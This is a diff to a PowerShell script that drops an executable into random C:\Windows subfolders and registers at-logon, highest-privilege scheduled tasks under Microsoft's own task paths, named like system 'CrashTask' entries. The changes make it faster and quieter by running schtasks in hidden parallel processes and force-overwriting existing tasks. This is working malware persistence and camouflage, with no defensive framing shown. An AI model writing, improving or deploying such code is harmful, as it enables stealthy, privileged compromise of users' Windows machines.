@@ -111,30 +111,46 @@ foreach ($dll in $dllNames) {
     }
 }
 
-$paths = Get-ScheduledTask |
+$allTasks = Get-ScheduledTask
+$paths = @($allTasks |
     Where-Object {
         $_.TaskPath -like '\Microsoft\Windows\*' -and
         $_.Actions.CimClass.CimClassName -contains 'MSFT_TaskExecAction'
     } |
-    Select-Object -ExpandProperty TaskPath -Unique
+    Select-Object -ExpandProperty TaskPath -Unique)
 
-$task_names = $paths | ForEach-Object {
+$task_names = @($paths | ForEach-Object {
     "$(($_ -split '\\')[-2]) CrashTask"
+})
+
+$existingTaskNames = New-Object 'System.Collections.Generic.HashSet[string]' ([StringComparer]::OrdinalIgnoreCase)
+foreach ($t in $allTasks) {
+    [void]$existingTaskNames.Add($t.TaskPath + $t.TaskName)
 }
 
 $root  = 'C:\Windows'
-$depth = 3
 
-$allFolders = Get-ChildItem -Path $root -Directory -Recurse -ErrorAction SilentlyContinue |
-    Where-Object {
-        $relative = $_.FullName.Substring($root.Length).Trim('\')
-        ($relative -split '\\').Count -eq $depth
+# Enumerate only levels 1..3 with .NET (Get-ChildItem -Recurse walked the whole
+# tree, ~150 s). WinSxS and servicing are protected system stores: copying there
+# always fails as Administrator and WinSxS alone is ~90% of the scan time.
+$skipTopLevel = @('WinSxS', 'servicing')
+$allFolders = New-Object 'System.Collections.Generic.List[string]'
+$topDirs = @()
+try { $topDirs = [System.IO.Directory]::GetDirectories($root) } catch { }
+foreach ($dir1 in $topDirs) {
+    if ($skipTopLevel -contains [System.IO.Path]::GetFileName($dir1)) { continue }
+    try { $dirs2 = [System.IO.Directory]::GetDirectories($dir1) } catch { continue }
+    foreach ($dir2 in $dirs2) {
+        try { $dirs3 = [System.IO.Directory]::GetDirectories($dir2) } catch { continue }
+        foreach ($dir3 in $dirs3) { $allFolders.Add($dir3) }
     }
+}
 
 $count    = $task_names.Count
-$selected = $allFolders |
-    Select-Object -ExpandProperty FullName |
-    Get-Random -Count ([Math]::Min($count, ($allFolders | Measure-Object).Count))
+$selected = @()
+if ($allFolders.Count -gt 0 -and $count -gt 0) {
+    $selected = @($allFolders | Get-Random -Count $allFolders.Count)
+}
 
 $exePath = Join-Path (Get-Location) $exeName
 
@@ -149,6 +165,7 @@ Write-Host "Source exe: $exePath" -ForegroundColor Green
 $copied = @()
 
 foreach ($folder in $selected) {
+    if ($copied.Count -ge $count) { break }
     $dest = Join-Path $folder $exeInDirectory
     try {
         Copy-Item -Path $exePath -Destination $dest -Force -ErrorAction Stop
@@ -166,6 +183,35 @@ if ($pairCount -lt $paths.Count) {
     Write-Warning "Only $pairCount tasks will be created (paths=$($paths.Count), copied=$($copied.Count))."
 }
 
+$maxParallel = 8
+$running = New-Object 'System.Collections.Generic.List[object]'
+
+function Complete-SchtasksJob {
+    param($TaskJob)
+    $exitCode = 1
+    $errText = ''
+    try {
+        $TaskJob.Proc.WaitForExit()
+        $exitCode = $TaskJob.Proc.ExitCode
+        if ($exitCode -ne 0) {
+            $errText = $TaskJob.Proc.StandardError.ReadToEnd().Trim()
+        }
+    }
+    catch { }
+    try { $TaskJob.Proc.Dispose() } catch { }
+    if ($exitCode -eq 0) {
+        Write-Host "TASK OK   -> $($TaskJob.FullName)" -ForegroundColor Green
+    }
+    else {
+        if ($errText) {
+            Write-Host "TASK FAIL -> $($TaskJob.FullName) : $errText" -ForegroundColor Red
+        }
+        else {
+            Write-Host "TASK FAIL -> $($TaskJob.FullName)" -ForegroundColor Red
+        }
+    }
+}
+
 for ($i = 0; $i -lt $pairCount; $i++) {
     $taskPath   = $paths[$i]
     $taskName   = $task_names[$i]
@@ -173,26 +219,38 @@ for ($i = 0; $i -lt $pairCount; $i++) {
 
     $fullTaskName = "$taskPath$taskName"
 
-    if (Get-ScheduledTask -TaskName $taskName -TaskPath $taskPath -ErrorAction SilentlyContinue) {
-        Write-Host "SKIP (exists) -> $fullTaskName" -ForegroundColor DarkYellow
-        continue
+    if ($existingTaskNames.Contains($fullTaskName)) {
+        Write-Host "UPDATING (exists) -> $fullTaskName" -ForegroundColor DarkYellow
     }
 
     Write-Host "`nCreating task '$taskName' in '$taskPath' -> $exeForTask" -ForegroundColor Yellow
 
-    schtasks /create `
-        /tn "$fullTaskName" `
-        /tr "`"$exeForTask`"" `
-        /sc onlogon `
-        /rl highest `
-        /f
-
-    if ($LASTEXITCODE -eq 0) {
-        Write-Host "TASK OK   -> $fullTaskName" -ForegroundColor Green
+    while ($running.Count -ge $maxParallel) {
+        $job = $running[0]
+        $running.RemoveAt(0)
+        Complete-SchtasksJob $job
     }
-    else {
+
+    try {
+        $psi = New-Object System.Diagnostics.ProcessStartInfo
+        $psi.FileName = 'schtasks.exe'
+        $psi.Arguments = '/create /tn "' + $fullTaskName + '" /tr "\"' + $exeForTask + '\"" /sc onlogon /rl highest /f'
+        $psi.UseShellExecute = $false
+        $psi.CreateNoWindow = $true
+        $psi.RedirectStandardOutput = $true
+        $psi.RedirectStandardError = $true
+        $proc = [System.Diagnostics.Process]::Start($psi)
+        $running.Add([pscustomobject]@{ Proc = $proc; FullName = $fullTaskName })
+    }
+    catch {
         Write-Host "TASK FAIL -> $fullTaskName" -ForegroundColor Red
     }
+}
+
+while ($running.Count -gt 0) {
+    $job = $running[0]
+    $running.RemoveAt(0)
+    Complete-SchtasksJob $job
 }
 
 if (Test-Path $exePath) {
